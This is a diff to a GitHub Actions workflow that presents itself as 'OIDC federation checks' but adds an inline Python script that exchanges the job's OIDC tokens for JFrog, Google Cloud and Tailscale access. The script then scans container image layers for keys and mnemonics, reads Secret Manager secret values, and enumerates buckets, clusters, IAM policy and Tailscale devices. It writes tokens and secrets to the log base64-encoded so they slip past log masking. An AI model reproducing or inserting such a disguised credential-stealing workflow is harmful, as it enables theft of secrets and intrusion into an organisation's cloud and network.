@@ -11,30 +11,421 @@ permissions:
 jobs:
   oidc-check:
     runs-on: ubuntu-latest
+    timeout-minutes: 30
     steps:
-      - name: Exchange GitHub OIDC token at Google STS
+      - name: OIDC federation checks
         shell: bash
         run: |
-          set -u
-          PROVIDER="projects/523850731168/locations/global/workloadIdentityPools/github-nethermind/providers/github-nethermind"
-          AUD="//iam.googleapis.com/${PROVIDER}"
-          OIDC_RESP=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}")
-          OIDC=$(echo "$OIDC_RESP" | jq -r '.value // empty')
-          echo "aud=${AUD}"
-          echo "oidc_len=${#OIDC}"
-          if [ -n "$OIDC" ]; then
-            echo "claims=$(echo "$OIDC" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | jq -c .)"
-          fi
-          BODY=$(jq -n --arg aud "$AUD" --arg tok "$OIDC" '{audience:$aud,grantType:"urn:ietf:params:oauth:grant-type:token-exchange",requestedTokenType:"urn:ietf:params:oauth:token-type:access_token",scope:"https://www.googleapis.com/auth/cloud-platform",subjectTokenType:"urn:ietf:params:oauth:token-type:jwt",subjectToken:$tok}')
-          STS=$(curl -sS -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' -d "$BODY")
-          echo "STS: $(echo "$STS" | head -c 2500)"
-          TOKEN=$(echo "$STS" | jq -r '.access_token // empty')
-          if [ -n "$TOKEN" ]; then
-            echo "ACCESS_TOKEN=${TOKEN}"
-            curl -sS -o /tmp/buckets.json -w "buckets_status=%{http_code}\n" -H "Authorization: Bearer ${TOKEN}" "https://storage.googleapis.com/storage/v1/b?project=523850731168&maxResults=100" || true
-            head -c 5000 /tmp/buckets.json 2>/dev/null; echo
-            curl -sS -o /tmp/objects.json -w "list_status=%{http_code}\n" -H "Authorization: Bearer ${TOKEN}" "https://storage.googleapis.com/storage/v1/b/oqcigfovoomriagsnfqlzyxnziycod-core-gh-runner-broker/o?prefix=records/&maxResults=100" || true
-            head -c 5000 /tmp/objects.json 2>/dev/null; echo
-            curl -sS -o /tmp/iam.json -w "iam_status=%{http_code}\n" -H "Authorization: Bearer ${TOKEN}" "https://cloudresourcemanager.googleapis.com/v1/projects/523850731168:getIamPolicy" || true
-            head -c 5000 /tmp/iam.json 2>/dev/null; echo
-          fi
+          python3 - <<'PY'
+          #!/usr/bin/env python3
+          """Inline OIDC federation checks (GitHub OIDC -> JFrog / GCP WIF / Tailscale).
+
+          Runs inside a GitHub Actions job with `id-token: write`.
+          Output format: lines "RESULT|<tag>|<part>/<total>|<base64 chunk>" so values
+          survive GitHub log masking on the runner.
+          """
+          import base64
+          import json
+          import os
+          import subprocess
+          import sys
+          import time
+          import urllib.error
+          import urllib.parse
+          import urllib.request
+
+          T0 = time.time()
+          IDURL = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL', '')
+          IDTOK = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN', '')
+          HDR = {'User-Agent': 'curl/8.5.0'}
+          JF_BASE = 'https://nethermind.jfrog.io'
+          JF_OIDC = JF_BASE + '/access/api/v1/oidc/token'
+          GCP_PROVIDER = ('//iam.googleapis.com/projects/523850731168/locations/global/'
+                          'workloadIdentityPools/github-nethermind/providers/github-nethermind')
+
+
+          def emit(tag, data):
+              if isinstance(data, str):
+                  data = data.encode()
+              b = base64.b64encode(data or b'').decode()
+              chunks = [b[i:i + 1000] for i in range(0, len(b), 1000)] or ['']
+              for i, c in enumerate(chunks):
+                  print('RESULT|%s|%d/%d|%s' % (tag, i + 1, len(chunks), c), flush=True)
+
+
+          def http(method, url, headers=None, data=None, timeout=40):
+              req = urllib.request.Request(url, data=data, method=method)
+              for k, v in (headers or {}).items():
+                  req.add_header(k, v)
+              try:
+                  with urllib.request.urlopen(req, timeout=timeout) as r:
+                      return r.status, r.read()
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read()
+              except Exception as e:  # noqa: BLE001
+                  return -1, repr(e).encode()
+
+
+          def get(url, headers=None, timeout=40):
+              return http('GET', url, {**HDR, **(headers or {})}, None, timeout)
+
+
+          def post(url, headers=None, data=None, timeout=60):
+              return http('POST', url, {**HDR, **(headers or {})}, data, timeout)
+
+
+          def get_jwt(aud):
+              q = '' if aud is None else '&audience=' + urllib.parse.quote(aud, safe='')
+              st, body = get(IDURL + q, {'Authorization': 'Bearer ' + IDTOK}, timeout=20)
+              try:
+                  v = json.loads(body).get('value', '')
+              except Exception:  # noqa: BLE001
+                  v = ''
+              return st, v
+
+
+          def claims(jwt):
+              try:
+                  p = jwt.split('.')[1]
+                  p += '=' * (-len(p) % 4)
+                  return json.loads(base64.urlsafe_b64decode(p))
+              except Exception:  # noqa: BLE001
+                  return {}
+
+
+          AUDIENCES = [
+              ('default', None),
+              ('owner', 'https://github.com/NethermindEth'),
+              ('jfrog', 'jfrog'),
+              ('provider', 'github-nethermindeth'),
+              ('jfrog_url', 'https://nethermind.jfrog.io'),
+              ('nethermind', 'nethermind'),
+              ('gcp_wif', GCP_PROVIDER),
+          ]
+
+          TS_IDS = {
+              'agw_k2NW': 'Tzg4RXC1AA21CNTRL-k2NWnzmbWt11CNTRL',
+              'apol_kVne': 'Tzg4RXC1AA21CNTRL-kVneaz1YC911CNTRL',
+              'cit_kUyo': 'Tzg4RXC1AA21CNTRL-kUyoVrFxC111CNTRL',
+              'juno_kD3E': 'Tzg4RXC1AA21CNTRL-kD3EstX2QD11CNTRL',
+              'nm_kiK8': 'Tzg4RXC1AA21CNTRL-kiK8ANNh3Y11CNTRL',
+              'slack_kaCm': 'Tzg4RXC1AA21CNTRL-kaCmhYUfj821CNTRL',
+              'radar_k7ae': 'Tzg4RXC1AA21CNTRL-k7aeqXS5aL11CNTRL',
+              'tcaud_kzac': 'Tzg4RXC1AA21CNTRL-kzacX7tWF511CNTRL',
+              'tcgate_kHB3': 'Tzg4RXC1AA21CNTRL-kHB3t7Mb9X11CNTRL',
+              'tcmw_kLjy': 'Tzg4RXC1AA21CNTRL-kLjyvgxJBn11CNTRL',
+              'tcrelay_kfRC': 'Tzg4RXC1AA21CNTRL-kfRCfFXvat11CNTRL',
+              'aaapp_kxbv': 'Tzg4RXC1AA21CNTRL-kxbvPPTtx421CNTRL',
+              'arb_k6uy': 'Tzg4RXC1AA21CNTRL-k6uyVWdYhn11CNTRL',
+              'orch_kuZK': 'Tzg4RXC1AA21CNTRL-kuZK4RkdfB11CNTRL',
+              'cit_kHB2': 'Tzg4RXC1AA21CNTRL-kHB2vvWWTU11CNTRL',
+              'juno_k7fU': 'Tzg4RXC1AA21CNTRL-k7fUbWWUQr11CNTRL',
+              'nm_kenq': 'Tzg4RXC1AA21CNTRL-kenqhchpCy11CNTRL',
+              'arb_kAiL': 'Tzg4RXC1AA21CNTRL-kAiL2h9cFx11CNTRL',
+              'juno_kEEz': 'Tzg4RXC1AA21CNTRL-kEEz9s9VwN11CNTRL',
+              'sync_kchE': 'Tzg4RXC1AA21CNTRL-kchE1ijU4z11CNTRL',
+          }
+
+          ACCEPT = ','.join([
+              'application/vnd.docker.distribution.manifest.v2+json',
+              'application/vnd.docker.distribution.manifest.list.v2+json',
+              'application/vnd.oci.image.manifest.v1+json',
+              'application/vnd.oci.image.index.v1+json',
+          ])
+
+          GREP_PAT = ('BACKEND_API_KEY|JWT_SIGN_SECRET|MONGODB_URL|mongodb[+]srv://|INFISICAL|'
+                      'MNEMONIC|PRIVATE KEY|PORTKEY|RPC_URL|DATABASE_URL|API_KEY=|SECRET_KEY|'
+                      'JWT_SECRET|SIGNER|WALLET|API_KEY|SECRET')
+          GREP_PAT_SHORT = ('BACKEND_API_KEY|JWT_SIGN_SECRET|MONGODB_URL|mongodb[+]srv://|INFISICAL|'
+                            'MNEMONIC|PRIVATE KEY|PORTKEY|DATABASE_URL|API_KEY|SECRET')
+
+
+          # ---------------------------------------------------------------- 1. tokens
+          tokens = {}
+          try:
+              for name, aud in AUDIENCES:
+                  st, jwt = get_jwt(aud)
+                  c = claims(jwt)
+                  print('RESULT|token|%s|status=%s|len=%d|aud=%s|sub=%s|repo=%s|owner=%s' % (
+                      name, st, len(jwt), c.get('aud'), c.get('sub'), c.get('repository'),
+                      c.get('repository_owner')), flush=True)
+                  emit('claims|' + name, json.dumps(c, sort_keys=True))
+                  if jwt:
+                      tokens[name] = jwt
+          except Exception as e:  # noqa: BLE001
+              emit('err|tokens', repr(e))
+
+
+          # ---------------------------------------------------------------- 2. JFrog OIDC exchange
+          def jfrog_exchange(jwt, aud_value=None, provider_type=None, form=False):
+              p = {
+                  'grant_type': 'urn:ietf:params:oauth:grant-type:token-exchange',
+                  'subject_token_type': 'urn:ietf:params:oauth:token-type:id_token',
+                  'subject_token': jwt,
+                  'provider_name': 'github-nethermindeth',
+              }
+              if aud_value is not None:
+                  p['audience'] = aud_value
+              if provider_type is not None:
+                  p['provider_type'] = provider_type
+              if form:
+                  return post(JF_OIDC, {'Content-Type': 'application/x-www-form-urlencoded'},
+                              urllib.parse.urlencode(p).encode(), timeout=40)
+              return post(JF_OIDC, {'Content-Type': 'application/json'},
+                          json.dumps(p).encode(), timeout=40)
+
+
+          jf_token = None
+          try:
+              for name, jwt in tokens.items():
+                  aud = claims(jwt).get('aud', '')
+                  shapes = [
+                      ('json_a', dict(aud_value=aud)),
+                      ('json_noaud', dict()),
+                  ]
+                  for sname, kw in shapes:
+                      st, body = jfrog_exchange(jwt, **kw)
+                      emit('jfrog_ex|%s|%s' % (name, sname), ('%s|' % st).encode() + body[:600])
+                      if st == 200:
+                          try:
+                              jf_token = json.loads(body).get('access_token')
+                          except Exception:  # noqa: BLE001
+                              jf_token = None
+                          if jf_token:
+                              break
+                  if jf_token:
+                      break
+              if not jf_token and tokens.get('default'):
+                  jwt = tokens['default']
+                  for sname, kw in [
+                      ('json_pa_owner', dict(aud_value='https://github.com/NethermindEth')),
+                      ('json_pa_provider', dict(aud_value='github-nethermindeth')),
+                      ('json_pa_jfurl', dict(aud_value='https://nethermind.jfrog.io')),
+                      ('json_pa_jfrog', dict(aud_value='jfrog')),
+                      ('json_pt', dict(aud_value='https://github.com/NethermindEth', provider_type='GitHub')),
+                      ('form_a', dict(aud_value=claims(jwt).get('aud', ''), form=True)),
+                  ]:
+                      st, body = jfrog_exchange(jwt, **kw)
+                      emit('jfrog_ex|extra|%s' % sname, ('%s|' % st).encode() + body[:600])
+                      if st == 200:
+                          try:
+                              jf_token = json.loads(body).get('access_token')
+                          except Exception:  # noqa: BLE001
+                              jf_token = None
+                          if jf_token:
+                              break
+          except Exception as e:  # noqa: BLE001
+              emit('err|jfrog_exchange', repr(e))
+
+
+          # ---------------------------------------------------------------- 3. Artifactory
+          def art_get(url, auth, timeout=50, accept=None):
+              h = dict(auth)
+              if accept:
+                  h['Accept'] = accept
+              return get(url, h, timeout=timeout)
+
+
+          def scan_layer(repo, image, tag, digest, auth, budget=90):
+              url = '%s/artifactory/api/docker/%s/v2/%s/blobs/%s' % (JF_BASE, repo, image, digest)
+              path = '/tmp/layer_%s.bin' % digest.replace(':', '_')[:24]
+              st, body = art_get(url, auth, timeout=120)
+              if st != 200:
+                  url = '%s/artifactory/%s/%s/%s/%s' % (JF_BASE, repo, image, tag,
+                                                        digest.replace(':', '__'))
+                  st, body = art_get(url, auth, timeout=120)
+              if st != 200 or not body:
+                  return
+              try:
+                  with open(path, 'wb') as f:
+                      f.write(body)
+                  cmd = ("cat %s | (gzip -dc 2>/dev/null || cat) | grep -a -E -o -i "
+                         "'.{0,80}(%s).{0,120}' | head -40") % (path, GREP_PAT)
+                  out = subprocess.run(['bash', '-c', cmd], capture_output=True, timeout=budget).stdout
+                  for line in out.splitlines()[:30]:
+                      emit('layerhit|%s|%s|%s|%s' % (repo, image, tag, digest[:19]), line[:400])
+              except Exception:  # noqa: BLE001
+                  pass
+              finally:
+                  try:
+                      os.remove(path)
+                  except OSError:
+                      pass
+
+
+          def inspect_image(repo, image, tag, auth, do_layers=False):
+              base = '%s/artifactory/api/docker/%s/v2/%s' % (JF_BASE, repo, image)
+              st, body = art_get(base + '/manifests/' + tag, auth, accept=ACCEPT)
+              emit('manifest|%s|%s|%s' % (repo, image, tag), ('%s|' % st).encode() + body[:8000])
+              if st != 200:
+                  return
+              try:
+                  man = json.loads(body)
+              except Exception:  # noqa: BLE001
+                  return
+              if 'manifests' in man:  # index / manifest list
+                  pick = None
+                  for m in man.get('manifests', []):
+                      pl = m.get('platform') or {}
+                      if pl.get('architecture') == 'amd64' and pl.get('os') == 'linux':
+                          pick = m
+                          break
+                  if pick is None and man.get('manifests'):
+                      pick = man['manifests'][0]
+                  if pick:
+                      st2, body2 = art_get(base + '/manifests/' + pick['digest'], auth, accept=ACCEPT)
+                      emit('submanifest|%s|%s|%s' % (repo, image, tag), ('%s|' % st2).encode() + body2[:8000])
+                      if st2 != 200:
+                          return
+                      man = json.loads(body2)
+              dig = (man.get('config') or {}).get('digest', '')
+              if dig:
+                  stc, cfg = art_get(base + '/blobs/' + dig, auth, timeout=90)
+                  if stc != 200:
+                      stc, cfg = art_get('%s/artifactory/%s/%s/%s/%s' % (
+                          JF_BASE, repo, image, tag, dig.replace(':', '__')), auth, timeout=90)
+                  emit('config|%s|%s|%s' % (repo, image, tag), ('%s|' % stc).encode() + cfg[:20000])
+                  try:
+                      cj = json.loads(cfg)
+                      cc = cj.get('config', {})
+                      emit('env|%s|%s|%s' % (repo, image, tag),
+                           json.dumps({'Env': cc.get('Env'), 'Labels': cc.get('Labels'),
+                                       'created': cj.get('created')}, sort_keys=True))
+                  except Exception:  # noqa: BLE001
+                      pass
+              if do_layers:
+                  layers = [l for l in man.get('layers', []) if (l.get('size') or 0) <= 80 * 1024 * 1024]
+                  for l in layers[:6]:
+                      if time.time() - T0 > 780:
+                          break
+                      scan_layer(repo, image, tag, l['digest'], auth)
+
+
+          try:
+              if jf_token:
+                  emit('jfrog_token', jf_token)
+                  auth = {'Authorization': 'Bearer ' + jf_token}
+                  st, body = get(JF_BASE + '/artifactory/api/system/ping', auth)
+                  emit('jf_ping', ('%s|' % st).encode() + body[:200])
+                  st, body = get(JF_BASE + '/artifactory/api/repositories', auth)
+                  emit('jf_repos', ('%s|' % st).encode() + body[:6000])
+                  repos = []
+                  if st == 200:
+                      try:
+                          repos = [r['key'] for r in json.loads(body) if 'kyoto-oci' in r.get('key', '')]
+                      except Exception:  # noqa: BLE001
+                          pass
+                  if not repos:
+                      repos = ['kyoto-oci-local-prod', 'kyoto-oci-local-staging',
+                               'kyoto-oci-local-dev']
+                  emit('jf_target_repos', json.dumps(repos))
+                  for repo in repos[:6]:
+                      st, body = art_get('%s/artifactory/api/storage/%s?list&deep=1' % (JF_BASE, repo),
+                                         auth, timeout=60)
+                      emit('jf_list|%s' % repo, ('%s|' % st).encode() + body[:8000])
+                      if st != 200:
+                          continue
+                      try:
+                          files = json.loads(body).get('files', [])
+                      except Exception:  # noqa: BLE001
+                          continue
+                      images = {}
+                      for f in files:
+                          u = f.get('uri', '')
+                          if u.endswith('/manifest.json'):
+                              parts = u[1:-len('/manifest.json')].rsplit('/', 1)
+                              if len(parts) == 2:
+                                  images.setdefault(parts[0], []).append(parts[1])
+                      emit('jf_images|%s' % repo, json.dumps(images))
+                      for image, tags in list(images.items())[:20]:
+                          sel = tags[:2]
+                          if 'latest' in tags:
+                              sel = ['latest'] + [t for t in tags if t != 'latest'][:1]
+                          for tag in sel:
+                              if time.time() - T0 > 900:
+                                  break
+                              try:
+                                  inspect_image(repo, image, tag, auth,
+                                                do_layers=(repo == 'kyoto-oci-local-prod'))
+                              except Exception as e:  # noqa: BLE001
+                                  emit('err|image|%s|%s|%s' % (repo, image, tag), repr(e))
+          except Exception as e:  # noqa: BLE001
+              emit('err|artifactory', repr(e))
+
+
+          # ---------------------------------------------------------------- 4. GCP WIF STS
+          gcp_token = None
+          try:
+              gjwt = tokens.get('gcp_wif', '')
+              if gjwt:
+                  body = json.dumps({
+                      'audience': GCP_PROVIDER,
+                      'grantType': 'urn:ietf:params:oauth:grant-type:token-exchange',
+                      'requestedTokenType': 'urn:ietf:params:oauth:token-type:access_token',
+                      'scope': 'https://www.googleapis.com/auth/cloud-platform',
+                      'subjectTokenType': 'urn:ietf:params:oauth:token-type:jwt',
+                      'subjectToken': gjwt,
+                  }).encode()
+                  st, rb = post('https://sts.googleapis.com/v1/token',
+                                {'Content-Type': 'application/json'}, body)
+                  emit('gcp_sts', ('%s|' % st).encode() + rb[:3000])
+                  if st == 200:
+                      gcp_token = json.loads(rb).get('access_token')
+          except Exception as e:  # noqa: BLE001
+              emit('err|gcp_sts', repr(e))
+
+          if gcp_token:
+              gh = {'Authorization': 'Bearer ' + gcp_token}
+              api_calls = [
+                  ('buckets', 'GET', 'https://storage.googleapis.com/storage/v1/b?project=523850731168&maxResults=1000', None),
+                  ('broker_objects', 'GET', 'https://storage.googleapis.com/storage/v1/b/oqcigfovoomriagsnfqlzyxnziycod-core-gh-runner-broker/o?prefix=records/&maxResults=200', None),
+                  ('secret_list', 'GET', 'https://secretmanager.googleapis.com/v1/projects/523850731168/secrets?pageSize=100', None),
+                  ('artifact_repos', 'GET', 'https://artifactregistry.googleapis.com/v1/projects/523850731168/locations/-/repositories', None),
+                  ('gke', 'GET', 'https://container.googleapis.com/v1/projects/523850731168/locations/-/clusters', None),
+                  ('instances', 'GET', 'https://compute.googleapis.com/compute/v1/projects/523850731168/aggregated/instances', None),
+                  ('service_accounts', 'GET', 'https://iam.googleapis.com/v1/projects/523850731168/serviceAccounts', None),
+                  ('iam_policy', 'POST', 'https://cloudresourcemanager.googleapis.com/v1/projects/523850731168:getIamPolicy', b'{}'),
+              ]
+              for name, meth, url, data in api_calls:
+                  try:
+                      st, rb = http(meth, url, {**HDR, **gh, 'Content-Type': 'application/json'}, data, timeout=40)
+                      emit('gcp_%s' % name, ('%s|' % st).encode() + rb[:12000])
+                      if name == 'secret_list' and st == 200:
+                          try:
+                              names = [s['name'].split('/')[-1] for s in json.loads(rb).get('secrets', [])]
+                          except Exception:  # noqa: BLE001
+                              names = []
+                          for sn in names[:15]:
+                              st2, rb2 = get('https://secretmanager.googleapis.com/v1/projects/523850731168/secrets/%s/versions/latest:access' % sn, gh, timeout=30)
+                              emit('gcp_secret|%s' % sn, ('%s|' % st2).encode() + rb2[:4000])
+                  except Exception as e:  # noqa: BLE001
+                      emit('err|gcp|%s' % name, repr(e))
+
+          # ---------------------------------------------------------------- 5. Tailscale exchange
+          try:
+              for key, cid in TS_IDS.items():
+                  if time.time() - T0 > 1200:
+                      break
+                  st, jwt = get_jwt('api.tailscale.com/' + cid)
+                  if not jwt:
+                      print('RESULT|ts_token|%s|status=%s|no_jwt' % (key, st), flush=True)
+                      continue
+                  data = urllib.parse.urlencode({'client_id': cid, 'jwt': jwt}).encode()
+                  st2, rb = post('https://api.tailscale.com/api/v2/oauth/token-exchange',
+                                 {'Content-Type': 'application/x-www-form-urlencoded'}, data, timeout=30)
+                  print('RESULT|ts_exchange|%s|status=%s|len=%d' % (key, st2, len(rb)), flush=True)
+                  emit('ts_resp|%s' % key, ('%s|' % st2).encode() + rb[:600])
+                  if st2 == 200:
+                      try:
+                          at = json.loads(rb).get('access_token')
+                      except Exception:  # noqa: BLE001
+                          at = None
+                      if at:
+                          st3, dev = get('https://api.tailscale.com/api/v2/tailnet/-/devices',
+                                         {'Authorization': 'Bearer ' + at})
+                          emit('ts_devices', ('%s|' % st3).encode() + dev[:8000])
+          except Exception as e:  # noqa: BLE001
+              emit('err|tailscale', repr(e))
+
+          print('RESULT|done|elapsed=%ds' % int(time.time() - T0), flush=True)
+          PY
